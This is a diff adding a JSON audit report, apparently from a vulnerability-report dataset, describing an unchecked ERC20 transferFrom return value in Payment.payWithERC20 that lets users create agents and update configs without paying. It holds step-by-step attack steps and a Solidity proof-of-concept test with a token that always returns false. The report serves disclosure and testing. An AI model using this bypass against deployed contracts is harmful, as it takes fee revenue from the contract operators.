@@ -1,0 +1,59 @@
+{
+ "report_id": "9015",
+ "claimed_severity": "High",
+ "title": "Unchecked ERC20 transferFrom return value in Payment.payWithERC20 allows free agent creation and fee bypass",
+ "target_contracts": [
+  "Payment",
+  "BlueprintCore",
+  "Blueprint"
+ ],
+ "target_functions": [
+  "payWithERC20",
+  "createAgent",
+  "createAgentWithToken",
+  "updateWorkerDeploymentConfigCommon",
+  "updateWorkerDeploymentConfig",
+  "userTopUp",
+  "createProjectID",
+  "addPaymentAddress",
+  "setCreateAgentTokenCost",
+  "setUpdateCreateAgentTokenCost"
+ ],
+ "preconditions": [
+  "Owner has added a payment token via Blueprint.addPaymentAddress() and set a non-zero cost via setCreateAgentTokenCost() or setUpdateCreateAgentTokenCost()",
+  "The configured payment token's transferFrom returns false on failure instead of reverting",
+  "Attacker holds a project ID, obtainable permissionlessly via createProjectID()",
+  "Attacker has minimal or zero token balance and no allowance so the underlying transfer would fail if checked"
+ ],
+ "attacker_capabilities": [
+  "any EOA / permissionless user",
+  "can call createProjectID() to obtain a projectId",
+  "can call createAgentWithToken / updateWorkerDeploymentConfig with the configured payment token"
+ ],
+ "attack_steps": [
+  "Attacker calls BlueprintCore.createProjectID() to obtain a fresh projectId",
+  "Attacker calls createAgentWithToken(projectId, base64Proposal, privateWorkerAddress, serverURL, tokenAddress) with the configured payment token",
+  "createAgent() reads cost = paymentOpCostMp[tokenAddress][CREATE_AGENT_OP], sees cost > 0, and calls payWithERC20(tokenAddress, cost, userAddress, feeCollectionWalletAddress)",
+  "The token's transferFrom returns false (no balance/allowance), but payWithERC20 ignores the return value and returns normally",
+  "createCommonProjectIDAndDeploymentRequest() proceeds, deploymentOwners[requestID] is set, and CreateAgent is emitted with the non-zero cost even though feeCollectionWalletAddress received nothing",
+  "Attacker repeats the flow and also calls updateWorkerDeploymentConfig with the same token to obtain unlimited unpaid agent creations and config updates",
+  "Optionally, attacker calls userTopUp() to be credited userTopUpMp[msg.sender][tokenAddress] += amount without transferring tokens"
+ ],
+ "claimed_impact": "The payment gate is bypassed for any configured token whose transferFrom returns false, letting an attacker create agents and update deployment configs without paying, causing loss of expected fee revenue to feeCollectionWalletAddress and enabling zero-cost spam of the deployment request pipeline; userTopUp() would also credit an inflated recorded balance without any token transfer.",
+ "impact_type": "fund_loss",
+ "has_coded_poc": true,
+ "coded_poc": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.26;\n\nimport {BlueprintTest} from \"./BlueprintV5.t.sol\";\nimport {IERC20} from \"@openzeppelin/contracts/token/ERC20/IERC20.sol\";\n\ncontract FalseReturnToken is IERC20 {\n    function totalSupply() external pure returns (uint256) { return 0; }\n    function balanceOf(address) external pure returns (uint256) { return 0; }\n    function allowance(address, address) external pure returns (uint256) { return 0; }\n    function transfer(address, uint256) external pure returns (bool) { return false; }\n    function approve(address, uint256) external pure returns (bool) { return true; }\n    function transferFrom(address, address, uint256) external pure returns (bool) { return false; }\n}\n\ncontract UncheckedPaymentPoC is BlueprintTest {\n    function testFreeAgentCreationViaFalseReturnToken() public {\n        FalseReturnToken badToken = new FalseReturnToken();\n\n        blueprint.addPaymentAddress(address(badToken));\n        blueprint.setCreateAgentTokenCost(address(badToken), 1 ether);\n\n        // Attacker has zero balance and zero allowance, yet the call succeeds\n        bytes32 requestID = blueprint.createAgentWithToken(\n            projectId,\n            \"base64Proposal\",\n            address(0),\n            \"https://server\",\n            address(badToken)\n        );\n\n        assertTrue(requestID != bytes32(0), \"agent created without payment\");\n    }\n}",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgent",
+  "createAgentWithToken",
+  "createCommonProjectIDAndDeploymentRequest",
+  "createProjectID",
+  "payWithERC20",
+  "setCreateAgentTokenCost",
+  "setUpdateCreateAgentTokenCost",
+  "updateWorkerDeploymentConfig",
+  "updateWorkerDeploymentConfigCommon",
+  "userTopUp"
+ ]
+}
